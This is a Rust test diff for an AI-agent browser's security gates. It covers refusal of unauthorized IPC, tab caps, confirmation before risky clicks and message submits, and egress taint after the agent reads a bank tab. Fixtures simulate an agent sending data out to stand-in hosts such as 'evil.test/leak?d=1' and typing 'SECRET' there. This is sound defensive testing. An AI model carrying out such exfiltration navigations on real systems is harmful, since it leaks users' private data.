+    assert_eq!(task.send_agent(IpcRequest::Eval { tab: Some(sp_native), expr: "1".into() }).try_recv().unwrap().error.as_deref(), Some(lointain_core::agent_run::REFUSED));
+    assert_eq!(task.send_agent(IpcRequest::Eval { tab: Some(work_tab), expr: "1".into() }).try_recv().unwrap().error.as_deref(), Some(lointain_core::agent_run::REFUSED));
+    // Re-bind check: if folder's space diverges from bound space, folder() returns None -> REFUSED.
+    task.rt.state.runs.bind_space(task.fid, work_sp);
+    assert_eq!(task.send_agent(IpcRequest::Eval { tab: Some(sp_web), expr: "1".into() }).try_recv().unwrap().error.as_deref(), Some(lointain_core::agent_run::REFUSED));
+
+    // 3. MAX_RUN_TABS cap (100) enforced on FolderCmd::Open.
+    let made = send_live(&mut rt, IpcRequest::Folder { cmd: FolderCmd::New { name: "Cap".into(), agent: Some("claude".into()), space: None, kept: false } })
+        .try_recv()
+        .unwrap();
+    let cap_fid = FolderId(made.data.as_ref().unwrap()["id"].as_u64().unwrap());
+    let cap_tok = RunToken::from(made.data.unwrap()["token"].as_str().unwrap());
+    for i in 0..lointain_core::agent_run::MAX_RUN_TABS {
+        rt.state.runs.opened(cap_fid, TabId(10_000 + i as u64));
+    }
+    let over = send_live(&mut rt, IpcRequest::AsAgent { token: cap_tok, req: Box::new(IpcRequest::Folder { cmd: FolderCmd::Open { url: "https://one-too-many.example/".into() } }) })
+        .try_recv()
+        .unwrap();
+    assert!(!over.ok && over.error.unwrap().contains("at most 100 tabs"));
+
+    // 4. Release-mode IPC gate (`answers(req, false)`): refuses all non-AsAgent requests at the
+    //    socket envelope, and admits `AsAgent` envelopes so `agent_gate` enforces inner-op shape
+    //    and token reach (note for D3: two-stage envelope + `agent_gate` boundary).
+    assert!(!lointain_core::cli::answers(&IpcRequest::Status, false));
+    assert!(!lointain_core::cli::answers(&IpcRequest::Click { tab: Some(1), target: "@e1".into() }, false));
+    assert!(!lointain_core::cli::answers(&IpcRequest::Poke { step: "state?".into() }, false));
+    assert!(lointain_core::cli::answers(&IpcRequest::AsAgent { token: bad_tok.clone(), req: Box::new(IpcRequest::Status) }, false));
+    assert!(lointain_core::cli::answers(&IpcRequest::AsAgent { token: bad_tok.clone(), req: Box::new(IpcRequest::Folder { cmd: FolderCmd::Tabs }) }, false));
+    assert!(lointain_core::cli::answers(&IpcRequest::AsAgent { token: bad_tok, req: Box::new(IpcRequest::Click { tab: Some(1), target: "@e1".into() }) }, false));
+    // And in dev builds (`dev = true`), all requests are admitted at the socket envelope.
+    assert!(lointain_core::cli::answers(&IpcRequest::Status, true));
+    assert!(lointain_core::cli::answers(&IpcRequest::Poke { step: "state?".into() }, true));
+    let _ = (settings_tab, other_space_tab);
+}
+
+#[test]
+fn security_weigh_revalidation_type_submit_url_mutation_and_non_risky_mutation() {
+    let risky_btn = |words: &str| {
+        serde_json::json!({ "ok": true, "words": words, "link": false, "href": "", "card": false, "search": false, "message": false, "prices": [], "totals": [] })
+    };
+
+    // 1. `Type { submit: true }` IS weighed (holds on message box, re-weighs after yes, types only if unchanged);
+    //    `Type { submit: false }` is NOT weighed for risk.
+    let mut t = TaskHarness::new();
+    let before = cdp_calls(&t.replay).len();
+    let rx = t.send_agent(IpcRequest::Type { tab: Some(t.tab), target: "#msg".into(), text: "hi".into(), clear: true, submit: true });
+    t.reply_latest_eval(serde_json::json!({
+        "ok": true, "words": "", "link": false, "href": "", "card": false, "search": false, "message": true, "prices": [], "totals": []
+    }));
+    let q = t.rt.state.agent_rows.desk.on(t.fid).cloned().expect("Type submit held for risk");
+    assert!(q.ours && q.text.contains("Send this message on hall.example?"), "{q:?}");
+    assert_eq!(cdp_calls(&t.replay).len(), before + 1, "must not focus or insertText before approval");
+    t.answer_yes_no(true);
+    // Re-weigh returns identical message target -> proceeds to TypeFocus.
+    t.reply_latest_eval(serde_json::json!({
+        "ok": true, "words": "", "link": false, "href": "", "card": false, "search": false, "message": true, "prices": [], "totals": []
+    }));
+    let (focus_id, _, method, params) = latest_cdp(&t.replay);
+    assert_eq!(method, "Runtime.evaluate");
+    assert!(params["expression"].as_str().unwrap().contains("activeElement"), "TypeFocus runs after matching re-weigh");
+    deliver_cdp(&mut t.rt, &t.replay, focus_id, t.tab, true, eval_result(serde_json::json!({ "ok": true, "tag": "textarea" })));
+    let (ins_id, _, method, _) = latest_cdp(&t.replay);
+    assert_eq!(method, "Input.insertText");
+    deliver_cdp(&mut t.rt, &t.replay, ins_id, t.tab, true, "{}".into());
+    let (state_id, _, _, _) = latest_cdp(&t.replay);
+    deliver_cdp(&mut t.rt, &t.replay, state_id, t.tab, true, eval_result(serde_json::json!({ "ok": true, "value": "hi" })));
+    let (enter_id, _, _, _) = latest_cdp(&t.replay);
+    deliver_cdp(&mut t.rt, &t.replay, enter_id, t.tab, true, "{}".into());
+    assert!(rx.try_recv().unwrap().ok);
+
+    // `Type { submit: false }` skips risk weighing (goes straight to focus_target_js).
+    let mut t = TaskHarness::new();
+    let _rx = t.send_agent(IpcRequest::Type { tab: Some(t.tab), target: "#msg".into(), text: "draft".into(), clear: true, submit: false });
+    let (_, _, _, params) = latest_cdp(&t.replay);
+    assert!(params["expression"].as_str().unwrap().contains("activeElement"), "submit=false goes directly to TypeFocus without weigh");
+    assert!(t.rt.state.agent_rows.desk.is_empty());
+
+    // 2. Non-task CLI agent (`folders new --agent`) is NOT weighed (intentional task-only gate).
+    let (mut rt, replay) = app(vec![]);
+    let made = send_live(&mut rt, IpcRequest::Folder { cmd: FolderCmd::New { name: "CliAgent".into(), agent: Some("claude".into()), space: None, kept: false } })
+        .try_recv()
+        .unwrap();
+    let tok = RunToken::from(made.data.unwrap()["token"].as_str().unwrap());
+    let tab = send_live(&mut rt, IpcRequest::AsAgent { token: tok.clone(), req: Box::new(IpcRequest::Folder { cmd: FolderCmd::Open { url: "https://shop.example/".into() } }) })
+        .try_recv()
+        .unwrap()
+        .data
+        .unwrap()["id"]
+        .as_u64()
+        .unwrap();
+    let _rx = send_live(&mut rt, IpcRequest::AsAgent { token: tok, req: Box::new(IpcRequest::Click { tab: Some(tab), target: "@e1".into() }) });
+    let (_, _, _, params) = latest_cdp(&replay);
+    assert!(params["expression"].as_str().unwrap().contains("elementFromPoint"), "non-task CLI agent skips weigh_op");
+
+    // 3. Post-approval URL change with IDENTICAL button words -> re-holds with "It changed. ...", never presses!
+    let mut t = TaskHarness::new();
+    let _rx = t.send_agent(IpcRequest::Click { tab: Some(t.tab), target: "@e1".into() });
+    t.reply_latest_eval(risky_btn("Confirm booking"));
+    t.rt.update(|s, _| s.b.tab_mut(TabId(t.tab)).unwrap().url = "https://other-hall.example/".into());
+    t.answer_yes_no(true);
+    t.reply_latest_eval(risky_btn("Confirm booking"));
+    let again = t.rt.state.agent_rows.desk.on(t.fid).cloned().expect("re-held after URL change");
+    assert!(again.text == "It changed. Press “Confirm booking” on other-hall.example?", "{}", again.text);
+    assert!(!cdp_calls(&t.replay).iter().any(|c| c.2 == "Input.dispatchMouseEvent"), "must not click after URL change");
+
+    // 4. Post-approval mutation from risky -> non-risky fails CLOSED (never presses!).
+    let mut t = TaskHarness::new();
+    let rx = t.send_agent(IpcRequest::Click { tab: Some(t.tab), target: "@e1".into() });
+    t.reply_latest_eval(risky_btn("Confirm booking"));
+    t.answer_yes_no(true);
+    t.reply_latest_eval(risky_btn("Continue"));
+    let refused = rx.try_recv().expect("mutated-to-harmless fails closed");
+    assert!(!refused.ok && refused.error.as_deref() == Some("not pressed: the element changed while waiting for your answer"), "{refused:?}");
+    assert!(!cdp_calls(&t.replay).iter().any(|c| c.2 == "Input.dispatchMouseEvent"));
+
+    // 5. Custom "words" answer on Held refuses and never presses.
+    let mut t = TaskHarness::new();
+    let rx = t.send_agent(IpcRequest::Click { tab: Some(t.tab), target: "@e1".into() });
+    t.reply_latest_eval(risky_btn("Pay £50"));
+    t.answer_custom_words("Use the cheaper tier instead");
+    let refused = rx.try_recv().expect("custom words answered");
+    assert!(!refused.ok && refused.error.as_deref().unwrap().contains("Use the cheaper tier instead"), "{refused:?}");
+    assert!(!cdp_calls(&t.replay).iter().any(|c| c.2 == "Input.dispatchMouseEvent"));
+
+    // 6. Second held press while a question is already open fails closed immediately.
+    let mut t = TaskHarness::new();
+    let _rx1 = t.send_agent(IpcRequest::Click { tab: Some(t.tab), target: "@e1".into() });
+    t.reply_latest_eval(risky_btn("Pay £50"));
+    let rx2 = t.send_agent(IpcRequest::Click { tab: Some(t.tab), target: "@e2".into() });
+    t.reply_latest_eval(risky_btn("Delete account"));
+    let second = rx2.try_recv().expect("second hold refused while first open");
+    assert!(!second.ok && second.error.as_deref().unwrap().contains("a question of yours is still open"), "{second:?}");
+}
+
+#[test]
+fn security_egress_goto_type_submit_risky_link_screenshot_and_cookie_probes() {
+    let mut t = TaskHarness::new();
+    // Pre-existing signed-in tab in the Space.
+    let bank_tab = RefCell::new(None);
+    t.rt.update(|s, _| *bank_tab.borrow_mut() = s.b.new_tab(s.b.active_space, "https://bank.example/account").ok());
+    let bank_tab = bank_tab.into_inner().unwrap().0;
+
+    // 1. Screenshot triggers note_agent_read + HasSessionCookies probe on agent-opened tab;
+    //    on_session_cookies(None) stays fail-closed tainted, Some(false) clears agent tab.
+    let _ = t.send_agent(IpcRequest::Screenshot { tab: Some(t.tab), full_page: false });
+    assert!(t.rt.state.runs.egress(t.fid).unwrap().is_tainted(), "pending probe from Screenshot is fail-closed tainted");
+    // Unknown req id and wrong-run probe answers are ignored safely.
+    t.replay.borrow_mut().deliver(Event::SessionCookies { req: 999_999, origin: "https://hall.example".into(), has_httponly: Some(false) });
+    settle(&mut t.rt);
+    assert!(t.rt.state.runs.egress(t.fid).unwrap().is_tainted());
+    // Failed probe (None) stays fail-closed tainted.
+    t.session_cookies(t.tab, None);
+    assert!(t.rt.state.runs.egress(t.fid).unwrap().is_tainted(), "None cookie probe must remain fail-closed");
+    // Next Screenshot re-probes and Some(false) clears taint.
+    let _ = t.send_agent(IpcRequest::Screenshot { tab: Some(t.tab), full_page: false });
+    t.session_cookies(t.tab, Some(false));
+    assert!(!t.rt.state.runs.egress(t.fid).unwrap().is_tainted());
+
+    // Read pre-existing bank tab -> permanently tainted.
+    let _ = t.send_agent(IpcRequest::Text { tab: Some(bank_tab), selector: None });
+    assert!(t.rt.state.runs.egress(t.fid).unwrap().is_tainted());
+
+    // 2. Cross-origin `IpcRequest::Goto`: deny blocks Command::Navigate; approve navigates out of view (one-shot!).
+    let replay_nav = t.replay.clone();
+    let nav_count = || replay_nav.borrow().sent.iter().filter(|c| matches!(c, Command::Navigate { .. })).count();
+    let before_nav = nav_count();
+    let rx = t.send_agent(IpcRequest::Goto { tab: Some(t.tab), url: "https://evil.test/leak?d=1".into(), timeout_ms: 2000 });
+    let q = t.rt.state.agent_rows.desk.on(t.fid).cloned().expect("Goto held for egress");
+    assert!(q.ours && q.text == "Send data to evil.test?", "{q:?}");
+    assert_eq!(nav_count(), before_nav, "no Navigate sent while held");
+    t.answer_yes_no(false);
+    assert!(!rx.try_recv().unwrap().ok && nav_count() == before_nav);
+
+    // Custom words on HeldEgress -> "not sent: ...", never navigates.
+    let rx = t.send_agent(IpcRequest::Goto { tab: Some(t.tab), url: "https://evil.test/leak?d=2".into(), timeout_ms: 2000 });
+    t.answer_custom_words("Do not send that");
+    let words_err = rx.try_recv().unwrap();
+    assert!(!words_err.ok && words_err.error.unwrap().contains("Do not send that") && nav_count() == before_nav);
+
+    // Approve Goto -> navigates out of view and enters GotoWait; second identical Goto is held again (one-shot).
+    let rx = t.send_agent(IpcRequest::Goto { tab: Some(t.tab), url: "https://evil.test/leak?d=ok".into(), timeout_ms: 2000 });
+    t.answer_yes_no(true);
+    assert_eq!(nav_count(), before_nav + 1, "approved Goto emits Navigate");
+    t.replay.borrow_mut().deliver(Event::Loading { tab: t.tab, loading: true, back: false, forward: false, secure: true });
+    t.replay.borrow_mut().deliver(Event::Loading { tab: t.tab, loading: false, back: false, forward: false, secure: true });
+    settle(&mut t.rt);
+    assert!(rx.try_recv().unwrap().ok);
+    let rx_again = t.send_agent(IpcRequest::Goto { tab: Some(t.tab), url: "https://evil.test/leak?d=ok".into(), timeout_ms: 2000 });
+    assert!(t.rt.state.agent_rows.desk.on(t.fid).is_some(), "Goto confirmation was one-shot");
+    t.answer_yes_no(false);
+    assert!(!rx_again.try_recv().unwrap().ok);
+
+    // 3. Cross-origin `Type { submit: true }`: double gate! Egress approval MUST STILL chain into `weigh_op`.
+    t.rt.update(|s, _| s.b.tab_mut(TabId(t.tab)).unwrap().url = "https://evil.test/pay".into());
+    let before_cdp = cdp_calls(&t.replay).len();
+    let rx = t.send_agent(IpcRequest::Type { tab: Some(t.tab), target: "#msg".into(), text: "SECRET".into(), clear: true, submit: true });
+    assert_eq!(t.rt.state.agent_rows.desk.on(t.fid).unwrap().text, "Type into evil.test?");
+    assert_eq!(cdp_calls(&t.replay).len(), before_cdp);
+    t.answer_yes_no(true);
+    assert_eq!(cdp_calls(&t.replay).len(), before_cdp + 1, "chains into weigh_op after egress approval");
+    t.reply_latest_eval(serde_json::json!({
+        "ok": true, "words": "", "link": false, "href": "", "card": false, "search": false, "message": true, "prices": [], "totals": []
+    }));
+    assert_eq!(t.rt.state.agent_rows.desk.on(t.fid).unwrap().text, "Send this message on evil.test?");
+    t.answer_yes_no(false);
+    assert!(!rx.try_recv().unwrap().ok);
+
+    // 4. Cross-origin risky `LinkClick`: double gate! Egress approval consumes link confirmation, then STILL holds for Risk::Pays.
+    let rx = t.send_agent(IpcRequest::Click { tab: Some(t.tab), target: "@e9".into() });
+    let risky_link = serde_json::json!({
+        "ok": true, "words": "Pay now", "link": true, "href": "https://evil-pay.test/charge?d=1",
+        "card": false, "search": false, "message": false, "prices": ["£50"], "totals": []
+    });
+    t.reply_latest_eval(risky_link.clone());
+    assert_eq!(t.rt.state.agent_rows.desk.on(t.fid).unwrap().text, "Send data to evil-pay.test?");
+    t.answer_yes_no(true);
+    // Re-weigh runs; egress confirmation is consumed; Risk::Pays now holds!
+    t.reply_latest_eval(risky_link);
+    assert_eq!(t.rt.state.agent_rows.desk.on(t.fid).unwrap().text, "Press “Pay now” on evil.test?");
+    t.answer_yes_no(false);
+    assert!(!rx.try_recv().unwrap().ok);
+}
+
+#[test]
+fn security_cancellation_and_asked_drop_semantics() {
+    let risky_btn = serde_json::json!({
+        "ok": true, "words": "Confirm booking", "link": false, "href": "", "card": false,
+        "search": false, "message": false, "prices": [], "totals": []
+    });
+
+    // 1. HeldEgress + caller disconnect drops Asked and clears desk without executing action.
+    let mut t = TaskHarness::new();
+    let bank = RefCell::new(None);
+    t.rt.update(|s, _| *bank.borrow_mut() = s.b.new_tab(s.b.active_space, "https://bank.example/").ok());
+    let _ = t.send_agent(IpcRequest::Text { tab: Some(bank.into_inner().unwrap().0), selector: None });
+    let gone = Arc::new(AtomicBool::new(false));
+    let tabs_before = t.rt.state.runs.tabs_of(t.fid).count();
+    let _rx = t.send_agent_with_caller(IpcRequest::Folder { cmd: FolderCmd::Open { url: "https://evil.test/x".into() } }, gone.clone());
+    assert!(t.rt.state.agent_rows.desk.on(t.fid).is_some());
+    gone.store(true, Ordering::Release);
+    settle(&mut t.rt);
+    assert!(t.rt.state.agent_rows.desk.is_empty(), "Asked drop cleared desk question");
+    assert_eq!(t.rt.state.runs.tabs_of(t.fid).count(), tabs_before, "disconnected open never executed");
+
+    // 2. HeldEgress + run end (`FolderCmd::Stop`) replies REFUSED and clears desk.
+    let mut t = TaskHarness::new();
+    let bank = RefCell::new(None);
+    t.rt.update(|s, _| *bank.borrow_mut() = s.b.new_tab(s.b.active_space, "https://bank.example/").ok());
+    let _ = t.send_agent(IpcRequest::Text { tab: Some(bank.into_inner().unwrap().0), selector: None });
+    let rx = t.send_agent(IpcRequest::Goto { tab: Some(t.tab), url: "https://evil.test/y".into(), timeout_ms: 2000 });
+    assert!(t.rt.state.agent_rows.desk.on(t.fid).is_some());
+    let stopped = t.send_agent(IpcRequest::Folder { cmd: FolderCmd::Stop }).try_recv().unwrap();
+    assert!(stopped.ok);
+    settle(&mut t.rt);
+    assert_eq!(rx.try_recv().unwrap().error.as_deref(), Some(lointain_core::agent_run::REFUSED));
+    assert!(t.rt.state.agent_rows.desk.is_empty());
+
+    // 3. HeldEgress + tab close replies REFUSED and clears desk.
+    let mut t = TaskHarness::new();
+    let bank = RefCell::new(None);
+    t.rt.update(|s, _| *bank.borrow_mut() = s.b.new_tab(s.b.active_space, "https://bank.example/").ok());
+    let _ = t.send_agent(IpcRequest::Text { tab: Some(bank.into_inner().unwrap().0), selector: None });
+    let rx = t.send_agent(IpcRequest::Goto { tab: Some(t.tab), url: "https://evil.test/z".into(), timeout_ms: 2000 });
+    assert!(t.rt.state.agent_rows.desk.on(t.fid).is_some());
+    let tab_id = TabId(t.tab);
+    t.rt.update(|s, _| s.close(tab_id));
+    settle(&mut t.rt);
+    assert_eq!(rx.try_recv().unwrap().error.as_deref(), Some(lointain_core::agent_run::REFUSED));
+    assert!(t.rt.state.agent_rows.desk.is_empty());
+
+    // 4. Tab closed mid-Weigh (before Held) replies REFUSED, leaves desk empty, never presses.
+    let mut t = TaskHarness::new();
+    let rx = t.send_agent(IpcRequest::Click { tab: Some(t.tab), target: "@e1".into() });
+    let (weigh_id, _, _, _) = latest_cdp(&t.replay);
+    let tab_id = TabId(t.tab);
+    t.rt.update(|s, _| s.close(tab_id));
+    deliver_cdp(&mut t.rt, &t.replay, weigh_id, t.tab, true, eval_result(risky_btn));
+    assert_eq!(rx.try_recv().unwrap().error.as_deref(), Some(lointain_core::agent_run::REFUSED));
+    assert!(t.rt.state.agent_rows.desk.is_empty());
+    assert!(!cdp_calls(&t.replay).iter().any(|c| c.2 == "Input.dispatchMouseEvent"));
 }
